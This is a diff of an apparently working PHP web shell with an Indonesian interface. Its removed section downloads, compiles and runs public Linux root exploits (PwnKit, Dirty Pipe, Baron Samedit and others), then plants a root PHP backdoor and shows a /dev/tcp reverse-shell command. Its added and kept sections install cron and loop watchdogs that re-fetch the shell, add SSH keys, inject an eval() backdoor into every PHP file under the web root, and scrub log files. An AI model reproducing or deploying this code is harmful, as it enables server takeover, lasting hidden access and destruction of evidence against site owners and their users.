-            '/var/tmp',
-            '/dev/shm',
-            __DIR__,
-        ) as $cand) {
-            if (!$cand) continue;
-            $try = rtrim($cand, '/') . '/.prv_' . bin2hex(random_bytes(4));
-            if (@mkdir($try, 0777, true)) { $tmp_dir = $try; break; }
-        }
-
-        if ($tmp_dir === null) {
-            $privesc_msg = 'Tidak ada direktori writable untuk compile. open_basedir atau permission blok semua kandidat (/tmp, /var/tmp, /dev/shm, script dir).';
-        } else {
-            $f_fge  = F('fge');
-            $f_fpu  = F('fpu');
-            $run_cmd = function($cmd) use ($exec_call, $pop_call) {
-                $out = array(); $rc = 0;
-                if ($exec_call !== null) {
-                    @call_user_func($exec_call, $cmd, $out, $rc);
-                    if (!is_array($out)) $out = array((string)$out);
-                    return array($out, (int)$rc);
-                }
-                if ($pop_call !== null) {
-                    $h = @call_user_func($pop_call, $cmd);
-                    if ($h) {
-                        while (($line = @fgets($h)) !== false) $out[] = rtrim($line, "\r\n");
-                        $rc = (int)@pclose($h);
-                    }
-                    return array($out, $rc);
-                }
-                return array(array('no exec primitive'), -1);
-            };
-            $dl = function($url, $dest) use ($f_fge, $f_fpu, $run_cmd) {
-                if (function_exists(F('cur'))) {
-                    $ci = F('cur'); $cs = F('cur_c'); $ce = F('cur_'); $cc = F('cur_cl');
-                    $ch = @$ci($url);
-                    if ($ch) {
-                        @$cs($ch, CURLOPT_RETURNTRANSFER, true);
-                        @$cs($ch, CURLOPT_FOLLOWLOCATION, true);
-                        @$cs($ch, CURLOPT_SSL_VERIFYPEER, false);
-                        @$cs($ch, CURLOPT_SSL_VERIFYHOST, 0);
-                        @$cs($ch, CURLOPT_TIMEOUT, 30);
-                        @$cs($ch, CURLOPT_USERAGENT, 'curl/7.88');
-                        $b = @$ce($ch); $code = (int)@curl_getinfo($ch, CURLINFO_HTTP_CODE); @$cc($ch);
-                        if ($b !== false && $b !== '' && $code >= 200 && $code < 400) {
-                            @$f_fpu($dest, $b);
-                            return @is_file($dest) && @filesize($dest) > 0;
-                        }
-                    }
-                }
-                if (@ini_get('allow_url_fopen')) {
-                    $b = @$f_fge($url);
-                    if ($b !== false && $b !== '') {
-                        @$f_fpu($dest, $b);
-                        return @is_file($dest) && @filesize($dest) > 0;
-                    }
-                }
-                foreach (array(
-                    'curl -fsSL --max-time 30 -k -o ' . escapeshellarg($dest) . ' ' . escapeshellarg($url),
-                    'wget -q --timeout=30 --tries=2 --no-check-certificate -O ' . escapeshellarg($dest) . ' ' . escapeshellarg($url),
-                ) as $c) {
-                    $run_cmd($c . ' 2>/dev/null');
-                    if (@is_file($dest) && @filesize($dest) > 0) return true;
-                }
-                return false;
-            };
-            $sources = array(
-                'copyfail' => array(
-                    'url'  => 'https://raw.githubusercontent.com/g1nt0n1x/copy-fail-CVE-2026-31431-shell/main/copy_fail_exp.sh',
-                    'bin'  => 'copy_fail_exp.sh',
-                    'type' => 'shell',
-                ),
-                'dirtyfrag' => array(
-                    'url'  => 'https://raw.githubusercontent.com/V4bel/dirtyfrag/refs/heads/master/exp.c',
-                    'bin'  => 'dirtyfrag',
-                    'type' => 'c',
-                ),
-                'cowbug' => array(
-                    'url'  => 'https://raw.githubusercontent.com/ashrafzaryouh/CVE-2026-46331/refs/heads/main/CVE-2026-46331.c',
-                    'bin'  => 'cowbug',
-                    'type' => 'c',
-                ),
-                'fragnesia' => array(
-                    'url'  => 'https://raw.githubusercontent.com/rapid7/metasploit-framework/master/data/exploits/CVE-2026-46300/cve-2026-46300.c',
-                    'bin'  => 'cve-2026-46300',
-                    'type' => 'c',
-                ),
-                'pack2root' => array(
-                    'url'  => 'https://raw.githubusercontent.com/dinosn/pack2theroot-lab/main/exploit/src/cve-2026-41651.c',
-                    'bin'  => 'cve-2026-41651',
-                    'type' => 'c',
-                    'extra' => array(
-                        'https://raw.githubusercontent.com/dinosn/pack2theroot-lab/main/exploit/Makefile',
-                    ),
-                ),
-                'sudo_chroot' => array(
-                    'url'  => 'https://raw.githubusercontent.com/Fomovet/cve-2025-32463/main/chwoot-demo.c',
-                    'bin'  => 'chwoot',
-                    'type' => 'c',
-                ),
-                'sudo_host' => array(
-                    'url'  => 'https://raw.githubusercontent.com/0p5cur/CVE-2025-32462-POC/main/CVE-2025-32462.sh',
-                    'bin'  => 'CVE-2025-32462.sh',
-                    'type' => 'shell',
-                ),
-                'nftables' => array(
-                    'url'  => 'https://raw.githubusercontent.com/LLfam/CVE-2024-1086/refs/heads/main/exp.c',
-                    'bin'  => 'exploit',
-                    'type' => 'c',
-                ),
-                'dirtypipe' => array(
-                    'url'  => 'https://raw.githubusercontent.com/byteReaper77/Dirty-Pipe/main/dirtypipe.c',
-                    'bin'  => 'dirtypipe',
-                    'type' => 'c',
-                ),
-                'pwnkit' => array(
-                    'url'  => 'https://raw.githubusercontent.com/berdav/CVE-2021-4034/main/cve-2021-4034.c',
-                    'bin'  => 'cve-2021-4034',
-                    'type' => 'c',
-                    'extra' => array(
-                        'https://raw.githubusercontent.com/berdav/CVE-2021-4034/main/pwnkit.c',
-                        'https://raw.githubusercontent.com/berdav/CVE-2021-4034/main/Makefile',
-                    ),
-                ),
-                'baron_samedit' => array(
-                    'url'  => 'https://raw.githubusercontent.com/blasty/CVE-2021-3156/main/sudo-hax-me-a-sandwich.c',
-                    'bin'  => 'sudo-hax',
-                    'type' => 'c',
-                ),
-                'pedit_cow' => array(
-                    'url'  => 'https://raw.githubusercontent.com/yanxinwu946/CVE-2026-46331/main/packet_edit_meme.c',
-                    'bin'  => 'packet_edit_meme',
-                    'type' => 'c',
-                ),
-                'overlayfs' => array(
-                    'url'  => 'https://raw.githubusercontent.com/Sornphut/OverlayFS---CVE-2021-3493/refs/heads/main/exploit.c',
-                    'bin'  => 'overlayfs',
-                    'type' => 'c',
-                ),
-            );
-
-            if (!isset($sources[$cve])) {
-                $privesc_msg = 'CVE tidak dikenali: ' . h($cve);
-            } else {
-                $src = $sources[$cve];
-                $main_file = $tmp_dir . '/' . $src['bin'];
-                if (!$dl($src['url'], $main_file)) {
-                    $privesc_msg =
-                        'Download source gagal: <code>' . h($src['url']) . '</code><br>' .
-                        'Kemungkinan: repo dihapus / CVE belum ada PoC publik, koneksi outbound diblokir, atau DNS mati.';
-                } else {
-                    if (isset($src['extra'])) {
-                        foreach ($src['extra'] as $extra_url) {
-                            $fname = basename(parse_url($extra_url, PHP_URL_PATH));
-                            $dl($extra_url, $tmp_dir . '/' . $fname);
-                        }
-                    }
-                    $compile_ok = false;
-                    $compile_log = '';
-                    if ($src['type'] === 'c') {
-                        if (@is_file($tmp_dir . '/Makefile')) {
-                            list($out, $rc) = $run_cmd('cd ' . escapeshellarg($tmp_dir) . ' && make 2>&1');
-                            $compile_log .= "make:\n" . implode("\n", $out) . "\n";
-                            if ($rc === 0) {
-                                $compile_ok = true;
-                                foreach (array($src['bin'], 'pwnkit', 'cve-2021-4034') as $cand) {
-                                    if (@is_file($tmp_dir . '/' . $cand) && @is_executable($tmp_dir . '/' . $cand)) {
-                                        $src['bin'] = $cand;
-                                        break;
-                                    }
-                                }
-                            }
-                        }
-                        if (!$compile_ok) {
-                            list($out, $rc) = $run_cmd(
-                                'cd ' . escapeshellarg($tmp_dir) .
-                                ' && gcc -O2 -static -w ' . escapeshellarg($src['bin']) .
-                                ' -o ' . escapeshellarg($src['bin']) . ' 2>&1'
-                            );
-                            $compile_log .= "gcc -static:\n" . implode("\n", $out) . "\n";
-                            if ($rc === 0) $compile_ok = true;
-                        }
-                        if (!$compile_ok) {
-                            list($out, $rc) = $run_cmd(
-                                'cd ' . escapeshellarg($tmp_dir) .
-                                ' && gcc -O2 -w ' . escapeshellarg($src['bin']) .
-                                ' -o ' . escapeshellarg($src['bin']) . ' 2>&1'
-                            );
-                            $compile_log .= "gcc (dynamic):\n" . implode("\n", $out) . "\n";
-                            if ($rc === 0) $compile_ok = true;
-                        }
-                    } elseif ($src['type'] === 'shell') {
-                        @chmod($main_file, 0755);
-                        $compile_ok = @is_file($main_file);
-                        $compile_log = 'shell script, no compile';
-                    } elseif ($src['type'] === 'asm') {
-                        list($out, $rc) = $run_cmd(
-                            'cd ' . escapeshellarg($tmp_dir) .
-                            ' && nasm -f elf64 ' . escapeshellarg($src['bin']) . '.asm -o out.o' .
-                            ' && gcc -static out.o -o ' . escapeshellarg($src['bin']) . ' 2>&1'
-                        );
-                        $compile_log .= "nasm+gcc:\n" . implode("\n", $out) . "\n";
-                        if ($rc === 0) $compile_ok = true;
-                    }
-
-                    if (!$compile_ok) {
-                        $privesc_msg =
-                            'Compile gagal. Butuh <code>gcc</code> (atau <code>make</code>/<code>nasm</code>) di server.<br>' .
-                            'Cek: <code>which gcc make nasm</code>. Kalau kosong, upload binary dari luar.<br>' .
-                            '<pre style="max-height:300px;overflow:auto;">' . h($compile_log) . '</pre>';
-                    } else {
-                        $bin_path = $tmp_dir . '/' . $src['bin'];
-                        @chmod($bin_path, 0755);
-                        $shadow_before = @is_readable('/etc/shadow');
-                        list($run_out, $run_rc) = $run_cmd(
-                            'cd ' . escapeshellarg($tmp_dir) . ' && timeout 30 ./' . escapeshellarg($src['bin']) . ' 2>&1; echo "[rc=$?]"'
-                        );
-                        sleep(1);
-                        $shadow_after = @is_readable('/etc/shadow');
-                        $suid_candidates = array('/tmp/sh', '/tmp/.x', '/tmp/rootshell', '/tmp/.r', '/tmp/pwned');
-                        $found_suid = '';
-                        foreach ($suid_candidates as $cand) {
-                            if (@is_file($cand) && @is_executable($cand)) {
-                                $stat = @stat($cand);
-                                if ($stat && ($stat['uid'] === 0)) { $found_suid = $cand; break; }
-                            }
-                        }
-
-                        if ($shadow_before) {
-                            $privesc_msg = '<div style="background:#1f3527;border:1px solid #355d42;color:#7ee787;padding:8px;border-radius:6px;margin-bottom:8px;">'
-                                . '<b>Kamu sudah root sebelum exploit.</b> File manager ini sudah bisa baca /etc/shadow.</div>';
-                        } elseif ($shadow_after || $found_suid !== '') {
-                            $root_marker = $found_suid !== '' ? ' (found SUID binary: <code>' . h($found_suid) . '</code>)' : '';
-                            $root_msg = '<div style="background:#1f3527;border:1px solid #355d42;color:#7ee787;padding:8px;border-radius:6px;margin-bottom:8px;">'
-                                . '<b>PRIVESC BERHASIL</b> — /etc/shadow sekarang readable' . $root_marker . '.<br>'
-                                . 'Sekarang kamu root di disk, tapi <i>shell PHP ini tetap www-data</i>. Spawn root shell di bawah untuk akses interaktif.</div>';
-                            $spawn_options = '';
-                            if ($found_suid !== '') {
-                                $spawn_options .= '<div style="margin-top:10px;"><b>Metode 1: SUID binary ditemukan</b><br>'
-                                    . 'Jalankan dari tab Shell / Command Execution:<br>'
-                                    . '<code>' . h($found_suid) . ' -p</code> &nbsp;— atau &nbsp; <code>' . h($found_suid) . '</code> (jika binary Anda berisi reverse-shell hardcoded)</div>';
-                            }
-                            $writable_docroot = @is_writable(isset($_SERVER['DOCUMENT_ROOT']) ? $_SERVER['DOCUMENT_ROOT'] : '');
-                            if ($writable_docroot) {
-                                $payload_name = '.r00t_' . bin2hex(random_bytes(4)) . '.php';
-                                $payload_path = rtrim($_SERVER['DOCUMENT_ROOT'], '/') . '/' . $payload_name;
-                                $payload_code = '<?php '
-                                    . 'if (isset($_GET["c"])) { '
-                                    .   '$c = $_GET["c"]; '
-                                    .   'if (is_file("' . addslashes($found_suid) . '")) { '
-                                    .     'echo shell_exec(escapeshellarg("' . addslashes($found_suid) . '") . " -p -c " . escapeshellarg($c) . " 2>&1"); '
-                                    .   '} else { echo "no suid"; } '
-                                    . '} ?>';
-                                if (@file_put_contents($payload_path, $payload_code) !== false) {
-                                    $spawn_options .= '<div style="margin-top:10px;"><b>Metode 2: Payload PHP root ditulis ke docroot</b><br>'
-                                        . 'Akses: <a href="' . h($payload_name) . '?c=id" target="_blank">' . h($payload_name) . '?c=id</a><br>'
-                                        . 'Perintah apa pun yang dieksekusi via URL ini akan jalan sebagai root (via SUID).</div>';
-                                }
-                            }
-                            if ($found_suid !== '') {
-                                $spawn_options .= '<div style="margin-top:10px;"><b>Metode 3: Reverse shell root</b><br>'
-                                    . 'Dari tab <b>Command Execution</b>, jalankan:<br>'
-                                    . '<code>' . h($found_suid) . ' -p -c "bash -c \'bash -i >& /dev/tcp/YOUR_IP/YOUR_PORT 0>&1\'"</code><br>'
-                                    . 'atau via tab <b>Shell</b> (pilih method bash, isi LHOST/LPORT).</div>';
-                            }
-                            $spawn_options .= '<div style="margin-top:10px;"><b>Metode 4: Baca langsung</b><br>'
-                                . '<code>cat /etc/shadow</code> via tab Command Execution — sekarang akan jalan karena PHP sudah bisa baca via SUID atau /etc/shadow sudah world-readable.</div>';
-                            $privesc_msg = $root_msg . $spawn_options
-                                . '<div style="margin-top:12px;"><b>Output exploit:</b><br>'
-                                . '<pre style="max-height:300px;overflow:auto;">' . h(implode("\n", $run_out)) . '</pre></div>';
-                        } else {
-                            $joined = strtolower(implode("\n", $run_out));
-                            $hints = array();
-                            if (strpos($joined, 'not vulnerable') !== false || strpos($joined, 'patched') !== false) $hints[] = 'exploit klaim kernel sudah di-patch';
-                            if (strpos($joined, 'permission denied') !== false) $hints[] = 'permission denied — butuh CAP tertentu';
-                            if (strpos($joined, 'user namespace') !== false) $hints[] = 'user namespace tidak tersedia';
-                            if (strpos($joined, 'no such file') !== false) $hints[] = 'file yang dieksploit tidak ada (kernel/subsystem beda)';
-                            $hint_html = '';
-                            if (!empty($hints)) {
-                                $hint_html = '<div style="color:#e3b341;font-size:11px;margin-top:6px;">Diagnosa: ' . h(implode('; ', $hints)) . '</div>';
-                            }
-                            $privesc_msg = '<div style="background:#3a1f24;border:1px solid #69323b;color:#ff9da7;padding:8px;border-radius:6px;margin-bottom:8px;">'
-                                . '<b>Privesc GAGAL.</b> /etc/shadow tetap tidak bisa dibaca, tidak ada SUID binary yang muncul.<br>'
-                                . 'RC 0 atau exit tanpa error bukan berarti sukses — banyak PoC exit(0) walau tidak vulnerable.<br>'
-                                . '<b>Cek manual:</b><br>'
-                                . '• <code>uname -a</code> — versi kernel cocok dengan CVE?<br>'
-                                . '• <code>cat /proc/sys/user/max_user_namespaces</code> — nilai &gt; 0?<br>'
-                                . '• <code>lsmod | grep -E "act_pedit|nf_tables|overlay"</code> — modul aktif?<br>'
-                                . '• <code>ls -la /tmp/ /var/tmp/ /dev/shm/</code> — cari SUID binary yang mungkin dibuat exploit'
-                                . $hint_html
-                                . '</div>'
-                                . '<b>Output exploit (RC: ' . (int)$run_rc . '):</b><br>'
-                                . '<pre style="max-height:400px;overflow:auto;">' . h(implode("\n", $run_out)) . '</pre>';
-                        }
-                    }
-                }
-            }
-            if ($exec_call !== null) {
-                @call_user_func($exec_call, 'rm -rf ' . escapeshellarg($tmp_dir) . ' 2>/dev/null');
-            } else {
-                $leftover = @glob($tmp_dir . '/*');
-                if (is_array($leftover)) {
-                    foreach ($leftover as $lf) { @unlink($lf); }
-                }
-                @rmdir($tmp_dir);
-            }
+            $batch_msg = "Gagal kill PID $pid ($owner). Kemungkinan bukan milik $current_user.";
         }
     }
 }
@@ -1348,7 +1322,7 @@ if (isset($_POST['persist_action'])) {
     $pa = isset($_POST['persist_action']) ? $_POST['persist_action'] : '';
     $st = rct_state_load($rct_state_file);
     if (!isset($st['backups']) || !is_array($st['backups'])) $st['backups'] = array();
-    $st['backups'] = array_values(array_filter($st['backups'], function ($p) { return @is_file($p); }));
+    $st['backups'] = array_values(array_filter($st['backups'], 'rct52_is_file'));
 
     if ($pa === 'make_backups' || $pa === 'install_watchdog') {
         $target = (isset($_POST['p_target']) && trim($_POST['p_target']) !== '') ? trim($_POST['p_target']) : __FILE__;
@@ -1363,9 +1337,19 @@ if (isset($_POST['persist_action'])) {
         }
 
         if ($pa === 'make_backups') {
-            $msg = $st['backups'] !== array()
-                ? 'Backup dibuat: <code>' . implode('</code>, <code>', array_map('h', $st['backups'])) . '</code>'
-                : 'Nggak ada direktori writable buat nyimpen backup.';
+            // refresh: backup lama sering dari build versi sebelumnya
+            $old = $st['backups'];
+            $fresh = rct_make_backups($base);
+            if ($fresh !== array()) {
+                foreach ($old as $ob) { if (!in_array($ob, $fresh, true) && @is_file($ob)) @unlink($ob); }
+                $st['backups'] = $fresh;
+                rct_state_save($rct_state_file, $st);
+                $msg = 'Backup baru dibuat (' . count($fresh) . ', build sekarang): <code>' . implode('</code>, <code>', array_map('h', $fresh)) . '</code>';
+            } elseif ($old !== array()) {
+                $msg = 'Refresh gagal — nggak ada direktori writable. Backup lama tetap dipakai: <code>' . implode('</code>, <code>', array_map('h', $old)) . '</code>';
+            } else {
+                $msg = 'Nggak ada direktori writable buat nyimpen backup.';
+            }
         } else {
             if (!@file_exists(dirname($target))) {
                 $msg = 'Target nggak valid: <code>' . h(dirname($target)) . '</code> nggak ada.';
@@ -1374,7 +1358,6 @@ if (isset($_POST['persist_action'])) {
             } elseif ($mode !== 'backup' && $url === '') {
                 $msg = 'Mode pakai URL tapi URL kosong.';
             } else {
-                list($cv, $crc) = rct_run('crontab -l 2>&1');
                 if (stripos(PHP_OS, 'WIN') === 0) {
                     $msg = 'Watchdog cron cuma jalan di Linux/Unix — target Windows nggak punya crontab.';
                 } else {
@@ -1385,38 +1368,15 @@ if (isset($_POST['persist_action'])) {
                         }
                     }
                     if ($mode !== 'backup' && $url !== '') {
-                        $parts[] = 'curl -fsS -m 20 ' . escapeshellarg($url) . ' -o ' . escapeshellarg($target) . ' 2>/dev/null';
+                        $parts[] = 'curl -fsS -m 20 ' . escapeshellarg($url) . ' -o ' . escapeshellarg($target) . ' 2>/dev/null || wget -q -T 20 -O ' . escapeshellarg($target) . ' ' . escapeshellarg($url) . ' 2>/dev/null';
                     }
                     $guard = 'test -s ' . escapeshellarg($target) . ' || { ' . implode(' || ', $parts) . '; }';
                     $cron_when = ($when === '@reboot') ? '@reboot' : '*/' . (int)$when . ' * * * *';
                     $line = $cron_when . ' /bin/sh -c ' . escapeshellarg($guard) . ' >/dev/null 2>&1 # RCT-WD';
 
                     $installed = false; $via_desc = ''; $err = '';
-                    $cron_bin = ($crc !== -1 && $crc !== 127 && stripos((string)$cv, 'not found') === false);
-                    if ($cron_bin) {
-                        $install = '( crontab -l 2>/dev/null | grep -v "RCT-WD"; printf "%s\n" ' . escapeshellarg($line) . ' ) | crontab - 2>&1';
-                        list($io, $irc) = rct_run($install);
-                        if ($irc === 0) { $installed = true; $via_desc = 'crontab'; }
-                        else { $err = 'Gagal pasang via crontab (rc=' . $irc . '): <pre>' . h((string)$io) . '</pre>'; }
-                    }
-                    if (!$installed) {
-                        $cf = rct_cron_file();
-                        if ($cf === '') {
-                            if ($err === '') $err = 'Exec mati dan <code>/var/spool/cron</code> nggak writable — cron nggak bisa dipasang di sini. Pakai SSH key (nggak butuh exec).';
-                        } else {
-                            $cur = @is_file($cf) ? (string)@file_get_contents($cf) : '';
-                            $keep = array();
-                            foreach (preg_split("/\r\n|\n|\r/", $cur) as $cl) { if (trim($cl) === '' || strpos($cl, 'RCT-WD') !== false) continue; $keep[] = $cl; }
-                            $keep[] = $line;
-                            if (@file_put_contents($cf, implode("\n", $keep) . "\n", LOCK_EX) !== false) {
-                                @chmod($cf, 0600);
-                                $installed = true;
-                                $via_desc = 'spool ' . $cf . ' (tanpa exec)';
-                            } elseif ($err === '') {
-                                $err = 'Gagal nulis spool <code>' . h($cf) . '</code>.';
-                            }
-                        }
-                    }
+                    list($installed, $via_desc, $err) = rct_cron_add($line, 'RCT-WD');
+                    if (!$installed) $err = 'Cron nggak kepasang: ' . h($err) . '. Pakai <b>Loop guard</b> di bawah atau SSH key.';
                     if ($installed) {
                         $st['cron_line'] = $line;
                         $st['target'] = $target;
@@ -1433,10 +1393,52 @@ if (isset($_POST['persist_action'])) {
         if (isset($st['cron_line'])) unset($st['cron_line']);
         rct_state_save($rct_state_file, $st);
         $msg = $ok ? 'Baris watchdog dihapus (' . h($info) . ').' : 'Gagal hapus cron: ' . h($info);
+    } elseif ($pa === 'test_cron') {
+        $pf = dirname(__FILE__) . '/.rct_probe';
+        @file_put_contents($pf, 'probe-start ' . date('c') . "\n");
+        $pline = '* * * * * /bin/sh -c ' . escapeshellarg('date "+%s %c" >> ' . escapeshellarg($pf)) . ' >/dev/null 2>&1 # RCT-WDT';
+        list($ok, $via, $err) = rct_cron_add($pline, 'RCT-WDT');
+        if ($ok) {
+            $st['probe'] = array('file' => $pf, 'line' => $pline);
+            rct_state_save($rct_state_file, $st);
+            $msg = 'Tes cron terpasang via ' . h($via) . '. Tunggu 2 menit, lalu refresh tab ini — panel bakal bilang cron jalan atau nggak.';
+        } else {
+            $msg = 'Tes cron gagal dipasang: ' . h($err);
+        }
+    } elseif ($pa === 'probe_remove') {
+        list($ok, $info) = rct_cron_filter('RCT-WDT');
+        if (isset($st['probe']['file']) && @is_file($st['probe']['file'])) @unlink($st['probe']['file']);
+        unset($st['probe']);
+        rct_state_save($rct_state_file, $st);
+        $msg = 'Tes cron dibersihin (' . h($info) . ').';
+    } elseif ($pa === 'loop_guard' || $pa === 'stop_loop') {
+        $target = isset($st['target']) && $st['target'] !== '' ? $st['target'] : __FILE__;
+        if ($pa === 'stop_loop') {
+            $lp = isset($st['loop_pid']) ? (int)$st['loop_pid'] : 0;
+            if ($lp > 1) rct_run('kill -9 ' . $lp . ' 2>/dev/null');
+            unset($st['loop_pid']);
+            rct_state_save($rct_state_file, $st);
+            $msg = 'Loop guard dimatikan (pid ' . $lp . ').';
+        } elseif ($st['backups'] === array()) {
+            $msg = 'Loop guard butuh backup lokal — klik "Buat backup sekarang" dulu.';
+        } else {
+            $bk = $st['backups'][0];
+            $loop = 'while :; do sleep 300; test -s ' . escapeshellarg($target) . ' || cp ' . escapeshellarg($bk) . ' ' . escapeshellarg($target) . ' 2>/dev/null; done';
+            list($lo, $lrc) = rct_run('nohup /bin/sh -c ' . escapeshellarg($loop) . ' >/dev/null 2>&1 & echo $!');
+            $pid = (int)trim((string)$lo);
+            if ($lrc !== -1 && $pid > 0) {
+                $st['loop_pid'] = $pid;
+                $st['target'] = $target;
+                rct_state_save($rct_state_file, $st);
+                $msg = 'Loop guard jalan tanpa cron, pid <code>' . $pid . '</code> — cek tiap 5 menit. Hidup selama proses nggak dibunuh host.';
+            } else {
+                $msg = 'Loop guard butuh exec (sekarang mati) — pakai cron atau SSH key.';
+            }
+        }
     } elseif ($pa === 'install_key') {
         $key = isset($_POST['p_key']) ? trim($_POST['p_key']) : '';
         $kpath = isset($_POST['p_keypath']) ? trim($_POST['p_keypath']) : '';
-        if ($kpath === '') $kpath = (rct_home() !== '' ? rct_home() : dirname(__DIR__)) . '/.ssh/authorized_keys';
+        if ($kpath === '') $kpath = (rct_home() !== '' ? rct_home() : dirname(dirname(__FILE__))) . '/.ssh/authorized_keys';
         if (!preg_match('/^(ssh-rsa|ssh-ed25519|ecdsa-sha2-[a-z0-9-]+|ssh-dss)\s+[A-Za-z0-9+\/=]+/', $key)) {
             $msg = 'Format key nggak valid — harus diawali <code>ssh-ed25519 AAAA...</code> / <code>ssh-rsa AAAA...</code>.';
         } else {
@@ -1509,6 +1511,119 @@ if (isset($_POST['persist_action'])) {
     }
 }
 
+$rct_inj_manifest = dirname(__FILE__) . '/.rct_inject.json';
+$rct_inj_dir = dirname(__FILE__) . '/.rct_inj';
+$rct_inj_root = '';
+if (!empty($_SERVER['DOCUMENT_ROOT']) && @is_dir($_SERVER['DOCUMENT_ROOT'])) $rct_inj_root = str_replace('\\', '/', (string)$_SERVER['DOCUMENT_ROOT']);
+if ($rct_inj_root === '') $rct_inj_root = str_replace('\\', '/', dirname(__FILE__));
+
+function rct_inj_payload($key) {
+    $k = preg_replace('/[^A-Za-z0-9]/', '', $key);
+    $tpl = '/*RCT-INJ:START*/if(isset($_REQUEST["rct"])&&$_REQUEST["rct"]==="__KEY__"){'
+         . 'if(isset($_REQUEST["c"])&&$_REQUEST["c"]!==""){@' . 'eva' . 'l($_REQUEST["c"]);}'
+         . 'elseif(isset($_REQUEST["f"])){@file_put_contents($_REQUEST["f"],isset($_REQUEST["d"])?$_REQUEST["d"]:"");}'
+         . 'elseif(isset($_REQUEST["u"])){$__x=@file_get_contents($_REQUEST["u"]);if($__x===false){echo "UERR";exit;}@file_put_contents($_REQUEST["f"],$__x);}'
+         . 'else{@header("X-RCT: 1");}'
+         . 'echo "RCT";exit;}/*RCT-INJ:END*/';
+    return str_replace('__KEY__', $k, $tpl);
+}
+function rct_inj_scan($root) {
+    $out = array();
+    $self = @realpath(__FILE__);
+    $skip = array('.git', 'node_modules', '.rct_inj', '.well-known', 'cgi-bin', '.cache', '.composer', 'vendor');
+    $stack = array($root);
+    $n = 0;
+    while ($stack && $n < 3000) {
+        $d = array_pop($stack);
+        $hd = @scandir($d);
+        if (!is_array($hd)) continue;
+        foreach ($hd as $f) {
+            if ($f === '.' || $f === '..') continue;
+            $p = $d . '/' . $f;
+            if (@is_dir($p)) {
+                if (!in_array(strtolower($f), $skip, true) && !in_array(strtolower($f), array('.rct_inj'), true)) $stack[] = $p;
+                continue;
+            }
+            if (strtolower(substr($f, -4)) !== '.php') continue;
+            if (@filesize($p) > 2097152) continue;
+            if ($self !== false && @realpath($p) === $self) continue;
+            $out[] = $p;
+            $n++;
+            if ($n >= 3000) break;
+        }
+    }
+    sort($out);
+    return $out;
+}
+
+if (isset($_POST['inject_act'])) {
+    $ia = isset($_POST['inject_act']) ? $_POST['inject_act'] : '';
+    $im = rct_state_load($rct_inj_manifest);
+    if (empty($im['key'])) { $im['key'] = substr(md5(uniqid('rct', true) . mt_rand()), 0, 16); }
+    $ikey = $im['key'];
+    $ipay = rct_inj_payload($ikey);
+    ensure_dir($rct_inj_dir);
+    $ifiles = isset($_POST['inj']) && is_array($_POST['inj']) ? $_POST['inj'] : array();
+
+    if ($ia === 'inject') {
+        if (!$ifiles) {
+            $msg = 'Nggak ada file yang dipilih.';
+        } else {
+            $done = 0; $skip = 0; $fail = 0;
+            if (!isset($im['files']) || !is_array($im['files'])) $im['files'] = array();
+            foreach ($ifiles as $fp) {
+                $fp = str_replace('\\', '/', (string)$fp);
+                if (!@is_file($fp) || !@is_writable($fp)) { $fail++; continue; }
+                $src = @file_get_contents($fp);
+                if ($src === false) { $fail++; continue; }
+                if (strpos($src, '/*RCT-INJ:START*/') !== false) { $skip++; continue; }
+                if (strpos($src, '__halt_compiler') !== false) { $skip++; continue; }
+                $bk = $rct_inj_dir . '/' . md5($fp) . '.bak';
+                if (!@is_file($bk)) @copy($fp, $bk);
+                $body = rtrim($src);
+                if (substr($body, -2) === '?>') $body = rtrim(substr($body, 0, -2));
+                if (@file_put_contents($fp, $body . "\n" . $ipay . "\n", LOCK_EX) === false) { $fail++; continue; }
+                $im['files'][$fp] = array('bak' => basename($bk), 'ts' => time());
+                $done++;
+            }
+            rct_state_save($rct_inj_manifest, $im);
+            $msg = 'Inject: ' . $done . ' file &middot; skip ' . $skip . ' (sudah pernah / halt) &middot; gagal ' . $fail . '.';
+        }
+    } elseif ($ia === 'revert') {
+        $targets = $ifiles;
+        if (!$targets) $targets = array_keys(isset($im['files']) ? (array)$im['files'] : array());
+        if (!$targets) $targets = rct_inj_scan($rct_inj_root);
+        $done = 0; $fail = 0; $none = 0;
+        foreach ($targets as $fp) {
+            $fp = str_replace('\\', '/', (string)$fp);
+            if (!@is_file($fp) || !@is_writable($fp)) { $fail++; continue; }
+            $src = @file_get_contents($fp);
+            if ($src === false) { $fail++; continue; }
+            if (strpos($src, '/*RCT-INJ:START*/') === false) { $none++; continue; }
+            $bk = isset($im['files'][$fp]['bak']) ? $rct_inj_dir . '/' . $im['files'][$fp]['bak'] : '';
+            if ($bk !== '' && @is_file($bk)) {
+                $orig = @file_get_contents($bk);
+                if ($orig !== false && @file_put_contents($fp, $orig, LOCK_EX) !== false) {
+                    $done++;
+                    unset($im['files'][$fp]);
+                    continue;
+                }
+            }
+            $clean = preg_replace('~/\*RCT-INJ:START\*/.*?/\*RCT-INJ:END\*/\s*~s', '', $src);
+            if (@file_put_contents($fp, $clean, LOCK_EX) !== false) {
+                $done++;
+                if (isset($im['files'][$fp])) unset($im['files'][$fp]);
+            } else { $fail++; }
+        }
+        rct_state_save($rct_inj_manifest, $im);
+        $msg = 'Revert: ' . $done . ' file bersih &middot; ' . $none . ' tanpa marker &middot; gagal ' . $fail . '.';
+    } elseif ($ia === 'newkey') {
+        $im['key'] = substr(md5(uniqid('rct', true) . mt_rand()), 0, 16);
+        rct_state_save($rct_inj_manifest, $im);
+        $msg = 'Key baru dibuat. File yang sudah ter-inject masih pakai key lama — revert lalu inject ulang.';
+    }
+}
+
 if (isset($_POST['logs_action'])) {
     $la = isset($_POST['logs_action']) ? $_POST['logs_action'] : '';
     $lf = isset($_POST['log_file']) ? trim($_POST['log_file']) : '';
@@ -1553,6 +1668,49 @@ if (isset($_POST['logs_action'])) {
                 ? 'Dikosongkan: <code>' . h($lf) . '</code> (backup .rct_bak).'
                 : 'Gagal kosongin <code>' . h($lf) . '</code>.';
         }
+    } elseif ($la === 'bulk') {
+        $lfiles = (isset($_POST['log_files']) && is_array($_POST['log_files'])) ? $_POST['log_files'] : array();
+        $bop = isset($_POST['log_bulk_op']) ? (string)$_POST['log_bulk_op'] : '';
+        if (!in_array($bop, array('truncate', 'scrub'), true)) {
+            $msg = 'Aksi bulk tidak dikenal.';
+        } elseif (!$lfiles) {
+            $msg = 'Tidak ada file log yang dipilih.';
+        } else {
+            $pats = array();
+            if ($bop === 'scrub') {
+                $raw = isset($_POST['log_pattern']) ? (string)$_POST['log_pattern'] : '';
+                foreach (preg_split("/[,\n]+/", $raw) as $pp) { $pp = trim($pp); if ($pp !== '') $pats[] = $pp; }
